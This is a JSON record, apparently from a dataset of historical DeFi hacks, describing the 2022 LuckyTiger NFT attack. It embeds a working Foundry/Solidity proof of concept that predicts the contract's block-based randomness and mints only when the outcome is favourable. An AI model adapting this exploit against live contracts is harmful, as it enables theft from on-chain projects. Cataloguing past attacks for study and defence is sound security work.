@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20220824_luckytiger_nft",
+  "slug": "luckytigernft_predictingrando",
+  "vuln_type": "Predicting Random Numbers",
+  "protocol_name": "LuckyTiger NFT",
+  "attack_date": "2022-08-24",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "LuckyTiger NFT - Predicting Random Numbers",
+  "poc_template": "// SPDX-License-Identifier: GPL-3.0\n\npragma solidity ^0.8.13;\n\nimport \"forge-std/Test.sol\";\n\n/*\n    Attacker: 0x3392c91403f09ad3b7e7243dbd4441436c7f443c\n    Attack tx: https://etherscan.io/tx/0x804ff3801542bff435a5d733f4d8a93a535d73d0de0f843fd979756a7eab26af\n    poc refers to: https://github.com/0xNezha/luckyHack\n*/\n\ninterface NFT {\n    function balanceOf(\n        address _owner\n    ) external view returns (uint256 balance);\n}\n\ncontract luckyHack is Test {\n    event Log(string);\n\n    address owner = address(this);\n    address nftAddress = 0x9c87A5726e98F2f404cdd8ac8968E9b2C80C0967;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 15_403_430); // fork mainnet block number 15403430\n        vm.deal(address(this), 3 ether);\n        vm.deal(address(nftAddress), 5 ether);\n    }\n\n    function getRandom() public view returns (uint256) {\n        if (uint256(keccak256(abi.encodePacked(block.difficulty, block.timestamp))) % 2 == 0) {\n            return 0;\n        } else {\n            return 1;\n        }\n    }\n\n    function onERC721Received(address, address, uint256, bytes memory) public pure returns (bytes4) {\n        return this.onERC721Received.selector;\n    }\n\n    function testExploit() public {\n        vm.warp(1_661_351_167);\n        console.log(\"getRandom\", getRandom());\n\n        uint256 amount = 10;\n\n        if (uint256(keccak256(abi.encodePacked(block.difficulty, block.timestamp))) % 2 == 0) {\n            revert(\"Not lucky\");\n        }\n        bytes memory data = abi.encodeWithSignature(\"publicMint()\");\n\n        for (uint256 i = 0; i < amount; ++i) {\n            (bool status,) = address(nftAddress).call{value: 0.01 ether}(data);\n            if (!status) {\n                revert(\"error\");\n            } else {\n                emit Log(\"success\");\n            }\n        }\n\n        console.log(\"NFT we got:\", NFT(nftAddress).balanceOf(address(this)));\n    }\n\n    function getBalance() external view returns (uint256) {\n        return address(this).balance;\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-08/LuckyTiger_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false
+  }
+}
